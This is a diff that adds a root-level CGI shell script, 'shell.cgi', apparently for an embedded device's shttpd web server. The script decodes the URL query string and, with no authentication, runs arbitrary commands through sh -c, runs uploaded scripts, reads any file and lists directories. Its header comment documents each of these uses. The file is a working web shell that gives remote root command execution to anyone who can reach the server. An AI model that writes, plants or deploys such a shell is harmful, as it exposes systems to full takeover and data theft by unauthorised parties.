@@ -1,0 +1,25 @@
+#!/bin/sh
+# Root CGI v2. Everything is %XX- and +-decoded, so a single request is enough:
+#   ?cmd=ls%20-l%2F              any command
+#   ?run=/etc/shttpd/x.sh        script uploaded to the docroot
+#   ?cat=/proc/mounts            read a file
+#   ?ls=/etc                     list
+# Installed at /etc/shttpd/cgi-bin/shell.cgi with chmod 755 (root).
+PATH=/usr/sbin:/usr/bin:/sbin:/bin
+export PATH
+printf 'Content-Type: text/plain; charset=utf-8\r\nCache-Control: no-store\r\n\r\n'
+q="$QUERY_STRING"
+if [ -z "$q" ]; then
+    echo "uid=$(sed -n '/^Uid:/p' /proc/self/status)"
+    echo "uptime=$(cat /proc/uptime)"
+    df -k /mnt/UDISK 2>&1
+    exit 0
+fi
+d=$(printf '%b' "$(printf '%s' "$q" | sed 's/+/ /g; s/%/\\x/g')")
+case "$d" in
+    cmd=*) sh -c "${d#cmd=}" 2>&1 ;;
+    run=*) sh "${d#run=}" 2>&1 ;;
+    cat=*) cat "${d#cat=}" 2>&1 ;;
+    ls=*)  ls -la "${d#ls=}" 2>&1 ;;
+    *)     echo "desconocido: $d" ;;
+esac
